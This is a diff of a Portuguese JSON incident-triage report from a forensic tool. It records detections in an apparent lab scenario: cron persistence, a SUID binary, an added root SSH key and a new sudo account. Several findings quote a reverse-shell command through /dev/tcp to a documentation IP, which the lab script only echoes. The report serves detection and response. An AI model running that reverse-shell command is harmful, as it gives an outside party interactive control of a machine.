@@ -1,8 +1,8 @@
 {
-  "ferramenta": "bemtevi-forense v1.0.0-dev",
-  "gerado_em_utc": "2026-12-11T22:25:26.150471283Z",
-  "coleta": "srv-web01_INC-2027-001_20261211T222525Z.zip",
-  "linha_de_base": "srv-web01_BASE-2027_20261211T222523Z.zip",
+  "ferramenta": "pentefino-forense v1.0.0-dev",
+  "gerado_em_utc": "2026-12-14T14:14:13.625088736Z",
+  "coleta": "srv-web01_INC-2027-001_20261214T141413Z.zip",
+  "linha_de_base": "srv-web01_BASE-2027_20261214T141410Z.zip",
   "integridade_ok": true,
   "veredito": "Comprometimento provável: isole o equipamento da rede e acione o plano de resposta a incidentes.",
   "nivel": "crítica",
@@ -23,34 +23,34 @@
       "evidencias": [
         {
           "arquivo": "persistencia/cron_alvos.jsonl",
-          "trecho": "{\"caminho\":\"/usr/local/bin/bemtevi-lab-atualiza.sh\",\"citado_em\":[\"/etc/cron.d/bemtevi-lab-script\"],\"estado\":\"arquivo\",\"modo\":\"-rwxr-xr-x\",\"tamanho\":153,\"mtime_utc\":\"2026-12-11T22:25:25Z\",\"sha256\":\"65a8069d25952557e50c3a146c689df0f03a51c7872c922dbaa18ad1c0a03375\",\"texto\":true,\"conteudo\":\"#!/bin/sh\\n# BEMTEVI-LAB cenario L14: a linha abaixo so imprime o texto de um shell reverso.\\necho \\\"bash -i \u003e\u0026 …"
+          "trecho": "{\"caminho\":\"/usr/local/bin/pentefino-lab-atualiza.sh\",\"citado_em\":[\"/etc/cron.d/pentefino-lab-script\"],\"estado\":\"arquivo\",\"modo\":\"-rwxr-xr-x\",\"tamanho\":155,\"mtime_utc\":\"2026-12-14T14:14:13Z\",\"sha256\":\"aeaebd9f3456cf6edc4df4d78732022e610912ae067f66c34732231922f517cd\",\"texto\":true,\"conteudo\":\"#!/bin/sh\\n# PENTEFINO-LAB cenario L14: a linha abaixo so imprime o texto de um shell reverso.\\necho \\\"bash …"
         }
       ],
       "hashes": [
-        "65a8069d25952557e50c3a146c689df0f03a51c7872c922dbaa18ad1c0a03375"
+        "aeaebd9f3456cf6edc4df4d78732022e610912ae067f66c34732231922f517cd"
       ]
     },
     {
       "regra": "lnx.persistencia.cron_script",
       "severidade": "crítica",
-      "titulo": "Script chamado pelo cron contém comando suspeito: /usr/local/bin/bemtevi-lab-atualiza.sh",
-      "explicacao": "O cron executa este script periodicamente (agendado em /etc/cron.d/bemtevi-lab-script). O conteúdo indica shell reverso por /dev/tcp. A linha do agendamento, sozinha, não mostra isso.",
-      "recomendacao": "Preserve o script (SHA-256 65a8069d25952557e50c3a146c689df0f03a51c7872c922dbaa18ad1c0a03375), remova o agendamento e investigue quem criou ou alterou o arquivo.",
+      "titulo": "Script chamado pelo cron contém comando suspeito: /usr/local/bin/pentefino-lab-atualiza.sh",
+      "explicacao": "O cron executa este script periodicamente (agendado em /etc/cron.d/pentefino-lab-script). O conteúdo indica shell reverso por /dev/tcp. A linha do agendamento, sozinha, não mostra isso.",
+      "recomendacao": "Preserve o script (SHA-256 aeaebd9f3456cf6edc4df4d78732022e610912ae067f66c34732231922f517cd), remova o agendamento e investigue quem criou ou alterou o arquivo.",
       "tecnica": "T1053.003",
       "tecnica_nome": "Tarefa agendada: cron",
       "categoria": "persistencia",
       "evidencias": [
         {
           "arquivo": "persistencia/cron_alvos.jsonl",
-          "trecho": "/usr/local/bin/bemtevi-lab-atualiza.sh: echo \"bash -i \u003e\u0026 /dev/tcp/203.0.113.9/4444 0\u003e\u00261\" \u003e /dev/null"
+          "trecho": "/usr/local/bin/pentefino-lab-atualiza.sh: echo \"bash -i \u003e\u0026 /dev/tcp/203.0.113.9/4444 0\u003e\u00261\" \u003e /dev/null"
         }
       ],
-      "horario_utc": "2026-12-11T22:25:25Z",
+      "horario_utc": "2026-12-14T14:14:13Z",
       "arquivos_na_maquina": [
-        "/usr/local/bin/bemtevi-lab-atualiza.sh"
+        "/usr/local/bin/pentefino-lab-atualiza.sh"
       ],
       "hashes": [
-        "65a8069d25952557e50c3a146c689df0f03a51c7872c922dbaa18ad1c0a03375"
+        "aeaebd9f3456cf6edc4df4d78732022e610912ae067f66c34732231922f517cd"
       ]
     },
     {
@@ -62,12 +62,12 @@
       "categoria": "linha_de_base",
       "evidencias": [
         {
-          "arquivo": "arquivos/home/labbemtevi/.bashrc",
-          "trecho": "/home/labbemtevi/.bashrc (sha256 342099da4dd2)"
+          "arquivo": "arquivos/home/labpentefino/.bashrc",
+          "trecho": "/home/labpentefino/.bashrc (sha256 342099da4dd2)"
         },
         {
-          "arquivo": "arquivos/home/labbemtevi/.profile",
-          "trecho": "/home/labbemtevi/.profile (sha256 28b4a453b68d)"
+          "arquivo": "arquivos/home/labpentefino/.profile",
+          "trecho": "/home/labpentefino/.profile (sha256 28b4a453b68d)"
         }
       ],
       "novo_desde_linha_de_base": true
@@ -84,11 +84,11 @@
       "evidencias": [
         {
           "arquivo": "arquivos/suid_sgid.txt",
-          "trecho": "-rwsr-xr-x root root 39432 2026-12-11 22:25:25.6054090690 /var/tmp/bemtevi-lab-suid"
+          "trecho": "-rwsr-xr-x root root 39432 2026-12-14 14:14:13.0827196680 /var/tmp/pentefino-lab-suid"
         }
       ],
       "arquivos_na_maquina": [
-        "/var/tmp/bemtevi-lab-suid"
+        "/var/tmp/pentefino-lab-suid"
       ]
     },
     {
@@ -101,7 +101,7 @@
       "evidencias": [
         {
           "arquivo": "arquivos/suid_sgid.txt",
-          "trecho": "/var/tmp/bemtevi-lab-suid"
+          "trecho": "/var/tmp/pentefino-lab-suid"
         }
       ],
       "novo_desde_linha_de_base": true
@@ -116,7 +116,7 @@
       "evidencias": [
         {
           "arquivo": "arquivos/root/.ssh/authorized_keys",
-          "trecho": "/root/.ssh/authorized_keys: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFRSSUFHRU0tTEFCLWNoYXZl… BEMTEVI-LAB-cenario-L3"
+          "trecho": "/root/.ssh/authorized_keys: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFRSSUFHRU0tTEFCLWNoYXZl… PENTEFINO-LAB-cenario-L3"
         }
       ],
       "novo_desde_linha_de_base": true
@@ -130,16 +130,16 @@
       "categoria": "linha_de_base",
       "evidencias": [
         {
-          "arquivo": "arquivos/etc/cron.d/bemtevi-lab-script",
-          "trecho": "/etc/cron.d/bemtevi-lab-script: 0 0 30 2 * root /usr/local/bin/bemtevi-lab-atualiza.sh \u003e/dev/null 2\u003e\u00261"
+          "arquivo": "arquivos/etc/cron.d/pentefino-lab-script",
+          "trecho": "/etc/cron.d/pentefino-lab-script: 0 0 30 2 * root /usr/local/bin/pentefino-lab-atualiza.sh \u003e/dev/null 2\u003e\u00261"
         },
         {
-          "arquivo": "arquivos/etc/cron.d/bemtevi-lab-script",
-          "trecho": "/etc/cron.d/bemtevi-lab-script: 0 0 30 2 * root sh /tmp/.bemtevi-lab/payload.sh"
+          "arquivo": "arquivos/etc/cron.d/pentefino-lab-script",
+          "trecho": "/etc/cron.d/pentefino-lab-script: 0 0 30 2 * root sh /tmp/.pentefino-lab/payload.sh"
         },
         {
-          "arquivo": "arquivos/etc/cron.d/bemtevi-lab",
-          "trecho": "/etc/cron.d/bemtevi-lab: */30 * * * * root /bin/true bemtevi-lab-cron"
+          "arquivo": "arquivos/etc/cron.d/pentefino-lab",
+          "trecho": "/etc/cron.d/pentefino-lab: */30 * * * * root /bin/true pentefino-lab-cron"
         }
       ],
       "novo_desde_linha_de_base": true
@@ -154,7 +154,7 @@
       "evidencias": [
         {
           "arquivo": "arquivos/etc/group",
-          "trecho": "sudo: labbemtevi"
+          "trecho": "sudo: labpentefino"
         }
       ],
       "novo_desde_linha_de_base": true
@@ -171,14 +171,14 @@
       "evidencias": [
         {
           "arquivo": "arquivos/temporarios.csv",
-          "trecho": "2026-12-11T22:25:25Z  -rwxr-xr-x  /tmp/.bemtevi-lab/payload.sh  b23596d4175b99edcaaf7f5033525df6eaf6a66b46690a86701b9d914b68756c"
+          "trecho": "2026-12-14T14:14:13Z  -rwxr-xr-x  /tmp/.pentefino-lab/payload.sh  2750c4b7f09f3110e0d4d6e42ff0ec466c8cbecc8fe402b55bded4b622129a69"
         }
       ],
       "arquivos_na_maquina": [
-        "/tmp/.bemtevi-lab/payload.sh"
+        "/tmp/.pentefino-lab/payload.sh"
       ],
       "hashes": [
-        "b23596d4175b99edcaaf7f5033525df6eaf6a66b46690a86701b9d914b68756c"
+        "2750c4b7f09f3110e0d4d6e42ff0ec466c8cbecc8fe402b55bded4b622129a69"
       ]
     },
     {
@@ -192,16 +192,16 @@
       "categoria": "persistencia",
       "evidencias": [
         {
-          "arquivo": "arquivos/etc/cron.d/bemtevi-lab",
-          "trecho": "*/30 * * * * root /bin/true bemtevi-lab-cron"
+          "arquivo": "arquivos/etc/cron.d/pentefino-lab",
+          "trecho": "*/30 * * * * root /bin/true pentefino-lab-cron"
         },
         {
-          "arquivo": "arquivos/etc/cron.d/bemtevi-lab-script",
-          "trecho": "0 0 30 2 * root /usr/local/bin/bemtevi-lab-atualiza.sh \u003e/dev/null 2\u003e\u00261"
+          "arquivo": "arquivos/etc/cron.d/pentefino-lab-script",
+          "trecho": "0 0 30 2 * root /usr/local/bin/pentefino-lab-atualiza.sh \u003e/dev/null 2\u003e\u00261"
         },
         {
-          "arquivo": "arquivos/etc/cron.d/bemtevi-lab-script",
-          "trecho": "0 0 30 2 * root sh /tmp/.bemtevi-lab/payload.sh"
+          "arquivo": "arquivos/etc/cron.d/pentefino-lab-script",
+          "trecho": "0 0 30 2 * root sh /tmp/.pentefino-lab/payload.sh"
         }
       ]
     },
@@ -215,7 +215,7 @@
       "evidencias": [
         {
           "arquivo": "arquivos/etc/passwd",
-          "trecho": "labbemtevi (uid 1001, /bin/bash)"
+          "trecho": "labpentefino (uid 1001, /bin/bash)"
         }
       ],
       "novo_desde_linha_de_base": true
@@ -230,11 +230,11 @@
       "evidencias": [
         {
           "arquivo": "arquivos/temporarios.csv",
-          "trecho": "/tmp/.bemtevi-lab/payload.sh | b23596d4175b99edcaaf7f5033525df6eaf6a66b46690a86701b9d914b68756c"
+          "trecho": "/tmp/.pentefino-lab/payload.sh | 2750c4b7f09f3110e0d4d6e42ff0ec466c8cbecc8fe402b55bded4b622129a69"
         }
       ],
       "hashes": [
-        "b23596d4175b99edcaaf7f5033525df6eaf6a66b46690a86701b9d914b68756c"
+        "2750c4b7f09f3110e0d4d6e42ff0ec466c8cbecc8fe402b55bded4b622129a69"
       ],
       "novo_desde_linha_de_base": true
     },
@@ -264,11 +264,11 @@
       "categoria": "execucao",
       "evidencias": [
         {
-          "arquivo": "arquivos/home/labbemtevi/.mozilla/firefox/bemtevi-lab.default/places.sqlite",
-          "trecho": "Firefox de labbemtevi | https://bemtevi-lab.example.com/ferramenta-lab.exe -\u003e /home/labbemtevi/Downloads/ferramenta-lab.sh (4096 bytes, concluído) em 2026-12-11 22:25:25Z"
+          "arquivo": "arquivos/home/labpentefino/.mozilla/firefox/pentefino-lab.default/places.sqlite",
+          "trecho": "Firefox de labpentefino | https://pentefino-lab.example.com/ferramenta-lab.exe -\u003e /home/labpentefino/Downloads/ferramenta-lab.sh (4096 bytes, concluído) em 2026-12-14 14:14:13Z"
         }
       ],
-      "horario_utc": "2026-12-11T22:25:25.626Z"
+      "horario_utc": "2026-12-14T14:14:13.101409Z"
     },
     {
       "regra": "web.script_recente",
@@ -281,12 +281,12 @@
       "evidencias": [
         {
           "arquivo": "arquivos/web.csv",
-          "trecho": "/var/www/html/bemtevi-lab.php | modificado em 2026-12-11 22:25:25Z | 58 bytes | sha256 645fcfb76ae8cf64d7fb1fc9ae4b2f5df3556567674a1460efeaf8baae545f8a"
+          "trecho": "/var/www/html/pentefino-lab.php | modificado em 2026-12-14 14:14:13Z | 60 bytes | sha256 b512a4b2e8f411454412c296b63fca55bb599f5ac179f8abd3cdf6fed7198a39"
         }
       ],
-      "horario_utc": "2026-12-11T22:25:25Z",
+      "horario_utc": "2026-12-14T14:14:13Z",
       "hashes": [
-        "645fcfb76ae8cf64d7fb1fc9ae4b2f5df3556567674a1460efeaf8baae545f8a"
+        "b512a4b2e8f411454412c296b63fca55bb599f5ac179f8abd3cdf6fed7198a39"
       ]
     }
   ],
@@ -294,70 +294,70 @@
     {
       "categoria": "Arquivos de inicialização do shell",
       "tipo": "novo",
-      "item": "/home/labbemtevi/.bashrc (sha256 342099da4dd2)",
-      "arquivo": "arquivos/home/labbemtevi/.bashrc",
+      "item": "/home/labpentefino/.bashrc (sha256 342099da4dd2)",
+      "arquivo": "arquivos/home/labpentefino/.bashrc",
       "peso": "alta"
     },
     {
       "categoria": "Arquivos de inicialização do shell",
       "tipo": "novo",
-      "item": "/home/labbemtevi/.profile (sha256 28b4a453b68d)",
-      "arquivo": "arquivos/home/labbemtevi/.profile",
+      "item": "/home/labpentefino/.profile (sha256 28b4a453b68d)",
+      "arquivo": "arquivos/home/labpentefino/.profile",
       "peso": "alta"
     },
     {
       "categoria": "Binários SUID/SGID",
       "tipo": "novo",
-      "item": "/var/tmp/bemtevi-lab-suid",
+      "item": "/var/tmp/pentefino-lab-suid",
       "arquivo": "arquivos/suid_sgid.txt",
       "peso": "alta"
     },
     {
       "categoria": "Chaves SSH autorizadas",
       "tipo": "novo",
-      "item": "/root/.ssh/authorized_keys: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFRSSUFHRU0tTEFCLWNoYXZl… BEMTEVI-LAB-cenario-L3",
+      "item": "/root/.ssh/authorized_keys: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFRSSUFHRU0tTEFCLWNoYXZl… PENTEFINO-LAB-cenario-L3",
       "arquivo": "arquivos/root/.ssh/authorized_keys",
       "peso": "alta"
     },
     {
       "categoria": "Entradas de cron",
       "tipo": "novo",
-      "item": "/etc/cron.d/bemtevi-lab-script: 0 0 30 2 * root /usr/local/bin/bemtevi-lab-atualiza.sh \u003e/dev/null 2\u003e\u00261",
-      "arquivo": "arquivos/etc/cron.d/bemtevi-lab-script",
+      "item": "/etc/cron.d/pentefino-lab-script: 0 0 30 2 * root /usr/local/bin/pentefino-lab-atualiza.sh \u003e/dev/null 2\u003e\u00261",
+      "arquivo": "arquivos/etc/cron.d/pentefino-lab-script",
       "peso": "alta"
     },
     {
       "categoria": "Entradas de cron",
       "tipo": "novo",
-      "item": "/etc/cron.d/bemtevi-lab-script: 0 0 30 2 * root sh /tmp/.bemtevi-lab/payload.sh",
-      "arquivo": "arquivos/etc/cron.d/bemtevi-lab-script",
+      "item": "/etc/cron.d/pentefino-lab-script: 0 0 30 2 * root sh /tmp/.pentefino-lab/payload.sh",
+      "arquivo": "arquivos/etc/cron.d/pentefino-lab-script",
       "peso": "alta"
     },
     {
       "categoria": "Entradas de cron",
       "tipo": "novo",
-      "item": "/etc/cron.d/bemtevi-lab: */30 * * * * root /bin/true bemtevi-lab-cron",
-      "arquivo": "arquivos/etc/cron.d/bemtevi-lab",
+      "item": "/etc/cron.d/pentefino-lab: */30 * * * * root /bin/true pentefino-lab-cron",
+      "arquivo": "arquivos/etc/cron.d/pentefino-lab",
       "peso": "alta"
     },
     {
       "categoria": "Grupos privilegiados",
       "tipo": "novo",
-      "item": "sudo: labbemtevi",
+      "item": "sudo: labpentefino",
       "arquivo": "arquivos/etc/group",
       "peso": "alta"
     },
     {
       "categoria": "Contas com shell",
       "tipo": "novo",
-      "item": "labbemtevi (uid 1001, /bin/bash)",
+      "item": "labpentefino (uid 1001, /bin/bash)",
       "arquivo": "arquivos/etc/passwd",
       "peso": "média"
     },
     {
       "categoria": "Executáveis em pastas temporárias",
       "tipo": "novo",
-      "item": "/tmp/.bemtevi-lab/payload.sh | b23596d4175b99edcaaf7f5033525df6eaf6a66b46690a86701b9d914b68756c",
+      "item": "/tmp/.pentefino-lab/payload.sh | 2750c4b7f09f3110e0d4d6e42ff0ec466c8cbecc8fe402b55bded4b622129a69",
       "arquivo": "arquivos/temporarios.csv",
       "peso": "média"
     },
@@ -399,15 +399,15 @@
       },
       {
         "enderecos": [
-          "172.17.0.2/16"
+          "172.17.0.3/16"
         ],
         "flags": "up|broadcast|multicast|running",
-        "mac": "a2:21:27:62:fc:76",
+        "mac": "e2:59:34:5c:c3:c1",
         "nome": "eth0"
       }
     ],
-    "relogio_local": "2026-12-11T22:25:25.86719292Z",
-    "relogio_utc": "2026-12-11T22:25:25.86719292Z",
+    "relogio_local": "2026-12-14T14:14:13.340792093Z",
+    "relogio_utc": "2026-12-14T14:14:13.340792093Z",
     "so": "linux"
   },
   "artefatos_linux": {
@@ -418,25 +418,25 @@
   },
   "navegadores": {
     "bancos": [
-      "arquivos/home/labbemtevi/.mozilla/firefox/bemtevi-lab.default/places.sqlite"
+      "arquivos/home/labpentefino/.mozilla/firefox/pentefino-lab.default/places.sqlite"
     ],
     "visitas": 3,
     "downloads": 1
   },
   "downloads": [
     {
-      "horario_utc": "2026-12-11T22:25:25.626Z",
+      "horario_utc": "2026-12-14T14:14:13.101409Z",
       "tipo": "download",
       "navegador": "Firefox",
-      "usuario": "labbemtevi",
-      "perfil": "bemtevi-lab.default",
-      "url": "https://bemtevi-lab.example.com/ferramenta-lab.exe",
+      "usuario": "labpentefino",
+      "perfil": "pentefino-lab.default",
+      "url": "https://pentefino-lab.example.com/ferramenta-lab.exe",
       "titulo": "ferramenta-lab.exe",
-      "destino": "/home/labbemtevi/Downloads/ferramenta-lab.sh",
+      "destino": "/home/labpentefino/Downloads/ferramenta-lab.sh",
       "bytes": 4096,
       "estado": "concluído",
-      "fim_utc": "2026-12-11T22:25:27.626Z",
-      "arquivo": "arquivos/home/labbemtevi/.mozilla/firefox/bemtevi-lab.default/places.sqlite"
+      "fim_utc": "2026-12-14T14:14:15.101Z",
+      "arquivo": "arquivos/home/labpentefino/.mozilla/firefox/pentefino-lab.default/places.sqlite"
     }
   ],
   "risco": {
@@ -459,11 +459,11 @@
   "historia": {
     "passos": [
       {
-        "horario_utc": "2026-12-11T22:25:25Z",
+        "horario_utc": "2026-12-14T14:14:13Z",
         "fase": "Permanência na máquina",
         "fase_id": "persistencia",
-        "texto": "Script chamado pelo cron contém comando suspeito: /usr/local/bin/bemtevi-lab-atualiza.sh",
-        "detalhe": "/usr/local/bin/bemtevi-lab-atualiza.sh: echo \"bash -i \u003e\u0026 /dev/tcp/203.0.113.9/4444 0\u003e\u00261\" \u003e /dev/null",
+        "texto": "Script chamado pelo cron contém comando suspeito: /usr/local/bin/pentefino-lab-atualiza.sh",
+        "detalhe": "/usr/local/bin/pentefino-lab-atualiza.sh: echo \"bash -i \u003e\u0026 /dev/tcp/203.0.113.9/4444 0\u003e\u00261\" \u003e /dev/null",
         "severidade": "crítica",
         "regra": "lnx.persistencia.cron_script",
         "tecnica": "T1053.003"
@@ -474,7 +474,7 @@
         "fase": "Execução de programas",
         "fase_id": "execucao",
         "texto": "1 arquivo(s) executável(is) em /tmp, /var/tmp ou /dev/shm",
-        "detalhe": "2026-12-11T22:25:25Z -rwxr-xr-x /tmp/.bemtevi-lab/payload.sh b23596d4175b99edcaaf7f5033525df6eaf6a66b46690a86701b9d914b68756c",
+        "detalhe": "2026-12-14T14:14:13Z -rwxr-xr-x /tmp/.pentefino-lab/payload.sh 2750c4b7f09f3110e0d4d6e42ff0ec466c8cbecc8fe402b55bded4b622129a69",
         "severidade": "média",
         "regra": "lnx.arquivos.executaveis_temp",
         "tecnica": "T1074.001"
@@ -483,7 +483,7 @@
         "fase": "Permanência na máquina",
         "fase_id": "persistencia",
         "texto": "Agendamento do cron sem dono conhecido (3 ocorrências)",
-        "detalhe": "*/30 * * * * root /bin/true bemtevi-lab-cron",
+        "detalhe": "*/30 * * * * root /bin/true pentefino-lab-cron",
         "severidade": "média",
         "regra": "equipe.cron_fora_do_expediente",
         "tecnica": "T1053.003"
@@ -492,7 +492,7 @@
         "fase": "Ganho de privilégio",
         "fase_id": "privilegio",
         "texto": "Binário SUID/SGID fora dos diretórios do sistema",
-        "detalhe": "-rwsr-xr-x root root 39432 2026-12-11 22:25:25.6054090690 /var/tmp/bemtevi-lab-suid",
+        "detalhe": "-rwsr-xr-x root root 39432 2026-12-14 14:14:13.0827196680 /var/tmp/pentefino-lab-suid",
         "severidade": "alta",
         "regra": "lnx.arquivos.suid",
         "tecnica": "T1548.001"
@@ -501,7 +501,7 @@
         "fase": "Outros indícios",
         "fase_id": "outros",
         "texto": "Indicador de comprometimento encontrado (ip): 203.0.113.9 (C2 informado pela inteligência de ameaças)",
-        "detalhe": "{\"caminho\":\"/usr/local/bin/bemtevi-lab-atualiza.sh\",\"citado_em\":[\"/etc/cron.d/bemtevi-lab-script\"],\"estado\":\"arquivo\",\"modo\":\"-rwxr-xr-x\",\"tamanho\":153,\"mtime_utc\":\"2026-12-11T22:2…",
+        "detalhe": "{\"caminho\":\"/usr/local/bin/pentefino-lab-atualiza.sh\",\"citado_em\":[\"/etc/cron.d/pentefino-lab-script\"],\"estado\":\"arquivo\",\"modo\":\"-rwxr-xr-x\",\"tamanho\":155,\"mtime_utc\":\"2026-12-14T…",
         "severidade": "crítica",
         "regra": "ioc.ip"
       },
@@ -509,7 +509,7 @@
         "fase": "Outros indícios",
         "fase_id": "outros",
         "texto": "Arquivos de inicialização do shell: 2 itens novos desde a linha de base",
-        "detalhe": "/home/labbemtevi/.bashrc (sha256 342099da4dd2)",
+        "detalhe": "/home/labpentefino/.bashrc (sha256 342099da4dd2)",
         "severidade": "alta",
         "regra": "base.novo"
       },
@@ -517,7 +517,7 @@
         "fase": "Outros indícios",
         "fase_id": "outros",
         "texto": "Binários SUID/SGID: 1 item novo desde a linha de base",
-        "detalhe": "/var/tmp/bemtevi-lab-suid",
+        "detalhe": "/var/tmp/pentefino-lab-suid",
         "severidade": "alta",
         "regra": "base.novo"
       },
@@ -525,7 +525,7 @@
         "fase": "Outros indícios",
         "fase_id": "outros",
         "texto": "Chaves SSH autorizadas: 1 item novo desde a linha de base",
-        "detalhe": "/root/.ssh/authorized_keys: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFRSSUFHRU0tTEFCLWNoYXZl… BEMTEVI-LAB-cenario-L3",
+        "detalhe": "/root/.ssh/authorized_keys: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFRSSUFHRU0tTEFCLWNoYXZl… PENTEFINO-LAB-cenario-L3",
         "severidade": "alta",
         "regra": "base.novo"
       },
@@ -533,7 +533,7 @@
         "fase": "Outros indícios",
         "fase_id": "outros",
         "texto": "Entradas de cron: 3 itens novos desde a linha de base",
-        "detalhe": "/etc/cron.d/bemtevi-lab-script: 0 0 30 2 * root /usr/local/bin/bemtevi-lab-atualiza.sh \u003e/dev/null 2\u003e\u00261",
+        "detalhe": "/etc/cron.d/pentefino-lab-script: 0 0 30 2 * root /usr/local/bin/pentefino-lab-atualiza.sh \u003e/dev/null 2\u003e\u00261",
         "severidade": "alta",
         "regra": "base.novo"
       },
@@ -541,7 +541,7 @@
         "fase": "Outros indícios",
         "fase_id": "outros",
         "texto": "Grupos privilegiados: 1 item novo desde a linha de base",
-        "detalhe": "sudo: labbemtevi",
+        "detalhe": "sudo: labpentefino",
         "severidade": "alta",
         "regra": "base.novo"
       },
@@ -549,7 +549,7 @@
         "fase": "Outros indícios",
         "fase_id": "outros",
         "texto": "Contas com shell: 1 item novo desde a linha de base",
-        "detalhe": "labbemtevi (uid 1001, /bin/bash)",
+        "detalhe": "labpentefino (uid 1001, /bin/bash)",
         "severidade": "média",
         "regra": "base.novo"
       },
@@ -557,7 +557,7 @@
         "fase": "Outros indícios",
         "fase_id": "outros",
         "texto": "Executáveis em pastas temporárias: 1 item novo desde a linha de base",
-        "detalhe": "/tmp/.bemtevi-lab/payload.sh | b23596d4175b99edcaaf7f5033525df6eaf6a66b46690a86701b9d914b68756c",
+        "detalhe": "/tmp/.pentefino-lab/payload.sh | 2750c4b7f09f3110e0d4d6e42ff0ec466c8cbecc8fe402b55bded4b622129a69",
         "severidade": "média",
         "regra": "base.novo"
       },
@@ -576,8 +576,8 @@
       "Ganho de privilégio",
       "Outros indícios"
     ],
-    "inicio_utc": "2026-12-11T22:25:25Z",
-    "fim_utc": "2026-12-11T22:25:25Z",
+    "inicio_utc": "2026-12-14T14:14:13Z",
+    "fim_utc": "2026-12-14T14:14:13Z",
     "lacunas": [
       "Não há indício de como o acesso começou. Os registros podem não cobrir o período, ou a entrada pode ter sido por outra máquina.",
       "12 indício(s) não têm data conhecida e ficaram fora da ordem dos acontecimentos.",
@@ -600,21 +600,21 @@
       "achado": {
         "regra": "lnx.persistencia.cron_caminho",
         "severidade": "alta",
-        "titulo": "Cron executa arquivo de diretório temporário: bemtevi-lab-script",
-        "explicacao": "O agendamento executa /tmp/.bemtevi-lab/payload.sh, que fica numa pasta em que qualquer usuário grava. Programa legítimo não costuma ser instalado ali; é um lugar comum para o atacante deixar o que quer manter rodando.",
+        "titulo": "Cron executa arquivo de diretório temporário: pentefino-lab-script",
+        "explicacao": "O agendamento executa /tmp/.pentefino-lab/payload.sh, que fica numa pasta em que qualquer usuário grava. Programa legítimo não costuma ser instalado ali; é um lugar comum para o atacante deixar o que quer manter rodando.",
         "recomendacao": "Preserve o arquivo executado, analise-o e remova o agendamento depois de investigar quem o criou.",
         "tecnica": "T1053.003",
         "tecnica_nome": "Tarefa agendada: cron",
         "categoria": "persistencia",
         "evidencias": [
           {
-            "arquivo": "arquivos/etc/cron.d/bemtevi-lab-script",
-            "trecho": "0 0 30 2 * root sh /tmp/.bemtevi-lab/payload.sh"
+            "arquivo": "arquivos/etc/cron.d/pentefino-lab-script",
+            "trecho": "0 0 30 2 * root sh /tmp/.pentefino-lab/payload.sh"
           }
         ],
-        "horario_utc": "2026-12-11T22:25:25.643861054Z",
+        "horario_utc": "2026-12-14T14:14:13.11884341Z",
         "arquivos_na_maquina": [
-          "/tmp/.bemtevi-lab/payload.sh"
+          "/tmp/.pentefino-lab/payload.sh"
         ]
       },
       "motivo": "Script do laboratório, chamado LAB-1",
